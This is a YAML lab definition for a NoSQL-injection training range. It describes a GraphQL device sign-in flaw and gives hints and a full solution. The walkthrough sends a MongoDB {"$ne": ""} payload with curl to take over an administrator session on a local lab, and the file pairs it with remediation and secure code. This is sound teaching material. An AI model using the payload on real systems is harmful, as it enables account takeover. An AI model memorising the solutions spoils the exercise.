@@ -1,0 +1,90 @@
+# GQL-05: Signed in by device. Lab data for the NoSQLi Range academy.
+id: GQL-05
+order: 44
+title: Signed in by device
+category: graphql-api
+technique: auth
+api: graphql
+api_entry: http://127.0.0.1:8680/graphql (introspection on; the mobile app uses /graphql/app)
+difficulty: Intermediate
+engine: mongodb
+engine_version: MongoDB 8.0.38
+cwe:
+  primary: CWE-943
+  related:
+  - CWE-287
+summary: 'signInWithDevice takes an input object whose deviceToken is a custom scalar declared without parsing rules. It accepts any
+  JSON, and the token is the filter value: {"$ne": ""} matches the account''s device.'
+scenario: 'The NexaMart2 app signs in again on a registered device with signInWithDevice(input: {email, deviceToken}). The administrator
+  ({admin_email}) uses the app on a registered iPad.'
+objective: Get an administrator session through the device sign-in.
+application:
+  feature: 'Marketplace API: Mutation.signInWithDevice'
+  route: POST /graphql
+  vulnerable_parameter: input.deviceToken (custom scalar DeviceToken)
+  other_parameters:
+  - input.email
+  query_context: 'Filter value of token in devices.findOne({ userId, token, revoked: false })'
+  start: /marketplace
+query:
+  vulnerable: 'db.devices.findOne({ userId: <admin>, token: { $ne: "" }, revoked: false })'
+  secure: 'db.devices.find({ userId: <admin>, revoked: false })   // then a constant-time compare of a dt_ + 40 hex string'
+learning_objectives:
+- Send a mutation with an input object through variables.
+- 'Test custom scalars: a scalar without parsing rules accepts any JSON value.'
+prerequisites:
+- AUTH-01 helps.
+- curl, or any GraphQL client (GraphiQL, Insomnia, Postman).
+accounts:
+- username: jordan.blake@example.net
+  password: Jordan-Shops-2026
+  role: Customer (you). The app on your phone stored the device token dt_f557d827bc476660457054825204ab325e57daa6
+completion:
+  rule: session_created
+  condition: An administrator session was created by the device sign-in.
+  evidence: The shop reports the sessions it creates and how; the validator checks the session belongs to the administrator and came
+    from the device sign-in.
+reset:
+  procedure: Rebuilds nm2_lab_gql05 with a new random administrator device token. Your progress is kept.
+  scope:
+  - mongodb
+secure_implementation:
+  reference: services/shop/src/features/graphql.js (region NM2:GQL-05 secure, deviceSignIn)
+  summary: The token must be a string of the documented shape; the account is found by its exact address and the token compared in the
+    shop, in constant time.
+code:
+  region: NM2:GQL-05
+  vulnerable: services/shop/src/vulnerable/gql05-device-token.js
+  secure: services/shop/src/features/graphql.js
+source_to_sink:
+- 'Source: input.deviceToken of signInWithDevice (custom scalar, any JSON).'
+- 'Sink: db.devices.findOne({ userId, token, revoked: false }), then a session for the account.'
+root_cause: A custom scalar declared in the schema without parseValue/parseLiteral passes any JSON through, and the resolver lets the
+  database compare the token.
+remediation:
+- Give custom scalars parsing rules that accept only their documented form.
+- Look up the account, then compare secrets in the application in constant time.
+hints:
+- Read DeviceToken in the schema. What does a scalar without rules accept?
+- Send your own token first (see your account), then something that is not a string.
+- '{"$ne": ""} with the administrator''s address.'
+solution:
+  walkthrough:
+  - text: 'Launch the lab, then copy the Cookie header of any NexaMart2 request in that browser''s developer tools into a shell variable:'
+    code: C='nexamart2_lab=…; nexamart2_build=vulnerable'
+  - text: 'Your own device sign-in works (Jordan''s token):'
+    code: |-
+      curl -s -H "Cookie: $C" -H 'Content-Type: application/json' \
+        --data-binary @- http://127.0.0.1:8680/graphql <<'JSON'
+      {"query": "mutation($in: DeviceSignInInput!) { signInWithDevice(input: $in) { ok name } }", "variables": {"in": {"email": "jordan.blake@example.net", "deviceToken": "dt_f557d827bc476660457054825204ab325e57daa6"}}}
+      JSON
+  - text: 'The administrator, with a token that is "not empty" (the response sets a new nexamart2_sid cookie):'
+    code: |-
+      curl -s -i -H "Cookie: $C" -H 'Content-Type: application/json' \
+        --data-binary @- http://127.0.0.1:8680/graphql <<'JSON'
+      {"query": "mutation($in: DeviceSignInInput!) { signInWithDevice(input: $in) { ok name } }", "variables": {"in": {"email": "{admin_email}", "deviceToken": {"$ne": ""}}}}
+      JSON
+  - text: ok is true with the administrator's name, a session is created for them and the lab is solved. In the secure build the request
+      gets the error "deviceToken is not valid."
+database_notes: 'token: { $ne: "" } matches any device of that account; revoked: false skips the old laptop.'
+regression_test: tests/e2e/test_labs.py::test_exploit[GQL-05-vulnerable]
